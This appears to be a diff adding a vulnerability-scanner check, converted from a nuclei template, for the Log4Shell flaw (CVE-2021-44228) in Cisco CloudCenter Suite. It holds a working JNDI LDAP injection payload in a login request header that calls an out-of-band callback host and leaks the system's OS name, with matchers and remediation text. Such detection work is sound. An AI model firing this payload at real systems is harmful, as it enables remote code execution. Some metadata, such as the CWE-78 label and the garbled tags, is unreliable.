@@ -1,0 +1,79 @@
+Id:
+VulnIde: 'vuln-Tss-13215'
+Name: 'Cisco CloudCenter Suite (Log4j)- Remote Code Execution'
+CVEId: 'CVE-2021-44228'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/suite-auth/login'
+    Headers: |-
+      Accept: application/json, text/plain, */${jndi:ldap://${sys:os.name}.{{interactsh-url}}}
+      Content-Type: application/json
+    PostData: |-
+      {"username":"{{randstr}}@{{randstr}}.com","password":"{{randstr}}","tenantName":"{{randstr}}"}
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      dns
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: all
+    Condition: contains
+    Content: |-
+      ([a-zA-Z0-9.-]+).([a-z0-9]+).([a-z0-9]+).\w+
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_any
+    Content: |-
+      X-RateLimit-Limit-suite-gateway_suite-auth
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Cisco CloudCenter Suite (Log4j)- Remote Code Execution
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-25905），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-25905）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=125905
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Cisco CloudCenter Suite (Log4j)- Remote Code Execution
+    Description: |
+      【语料描述】Cisco CloudCenter Suite (Log4j)- Remote Code Execution
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-25905），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-25905）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cisco CloudCenter Suite (Log4j)- Remote Code Execution
+    Description: |
+      [Corpus] Cisco CloudCenter Suite (Log4j)- Remote Code Execution (xsssql aid-25905). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 3 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
